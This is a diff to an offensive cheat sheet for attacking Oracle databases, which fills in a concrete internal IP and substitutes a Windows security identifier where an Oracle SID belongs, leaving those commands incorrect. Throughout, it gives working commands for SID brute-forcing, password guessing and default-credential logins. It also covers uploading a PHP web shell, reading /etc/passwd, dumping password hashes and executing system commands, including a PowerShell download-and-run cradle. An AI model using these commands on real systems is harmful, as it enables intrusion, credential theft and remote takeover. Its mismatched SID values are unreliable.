@@ -23,10 +23,10 @@ Interact with the Oracle Database by identifying the System Identifier (SID), au
 
 ```bash
 # Nmap Service & SID Brute
-nmap -p 1521 --script oracle-sid-brute,oracle-tns-version <TARGET_IP> -oA oracle_enum
+nmap -p 1521 --script oracle-sid-brute,oracle-tns-version 172.16.5.25 -oA oracle_enum
 
 # ODAT All-in-One Scan
-./odat.py all -s <TARGET_IP> -p 1521
+./odat.py all -s 172.16.5.25 -p 1521
 ```
 
 ## Manual
@@ -34,7 +34,7 @@ nmap -p 1521 --script oracle-sid-brute,oracle-tns-version <TARGET_IP> -oA oracle
 ### Version Banner Grab
 
 ```bash
-nc -nv <TARGET_IP> 1521
+nc -nv 172.16.5.25 1521
 # Look for: Oracle TNS Listener 11.2.0.2.0
 ```
 
@@ -96,10 +96,10 @@ nc -nv <TARGET_IP> 1521
 
 ```bash
 # SID Brute Force
-nmap -p 1521 --script oracle-sid-brute <TARGET_IP>
+nmap -p 1521 --script oracle-sid-brute 172.16.5.25
 
 # ODAT Password Guesser
-./odat.py passwordguesser -s <TARGET_IP> -d <SID>
+./odat.py passwordguesser -s 172.16.5.25 -d S-1-5-21-3842939050-3880317879-2865463114
 ```
 
 ### EXPLOIT
@@ -121,10 +121,10 @@ Common defaults:
 
 ```bash
 # Connect via SQL*Plus
-sqlplus scott/tiger@<TARGET_IP>/<SID>
+sqlplus scott/tiger@172.16.5.25/S-1-5-21-3842939050-3880317879-2865463114
 
 # Connect as SYSDBA (if privs allow)
-sqlplus sys/password@<TARGET_IP>/<SID> as sysdba
+sqlplus sys/password@172.16.5.25/S-1-5-21-3842939050-3880317879-2865463114 as sysdba
 ```
 
 ### EXPLOIT
@@ -181,10 +181,10 @@ EXEC JAVACMDPROC('powershell -c "IEX(New-Object Net.WebClient).DownloadString(''
 
 ```bash
 # Upload File
-./odat.py utlfile -s <TARGET_IP> -d <SID> -U scott -P tiger --putFile /var/www/html shell.php ./shell.php
+./odat.py utlfile -s 172.16.5.25 -d S-1-5-21-3842939050-3880317879-2865463114 -U scott -P tiger --putFile /var/www/html shell.php ./shell.php
 
 # Download File
-./odat.py utlfile -s <TARGET_IP> -d <SID> -U scott -P tiger --getFile /etc/passwd passwd.txt
+./odat.py utlfile -s 172.16.5.25 -d S-1-5-21-3842939050-3880317879-2865463114 -U scott -P tiger --getFile /etc/passwd passwd.txt
 ```
 
 ### EXPLOIT (SQL)
@@ -215,7 +215,7 @@ After exploitation:
 EXEC JAVACMDPROC('id');
 
 -- Verify File Upload
-curl http://<TARGET_IP>/shell.php?cmd=id
+curl http://172.16.5.25/shell.php?cmd=id
 ```
 
 > [!SUCCESS]  
@@ -255,9 +255,9 @@ ORACLE ATTACKS
 
 |Goal|Command|
 |---|---|
-|SID Brute|`nmap -p 1521 --script oracle-sid-brute <IP>`|
-|All Enum|`./odat.py all -s <IP>`|
-|Connect|`sqlplus user/pass@<IP>/<SID>`|
+|SID Brute|`nmap -p 1521 --script oracle-sid-brute 172.16.5.25`|
+|All Enum|`./odat.py all -s 172.16.5.25`|
+|Connect|`sqlplus user/pass@172.16.5.25/S-1-5-21-3842939050-3880317879-2865463114`|
 |Dump Hashes|`SELECT name, password FROM sys.user$;`|
 |Exec Cmd (Java)|`EXEC JAVACMDPROC('whoami');`|
 |Upload File|`./odat.py utlfile ... --putFile ...`|
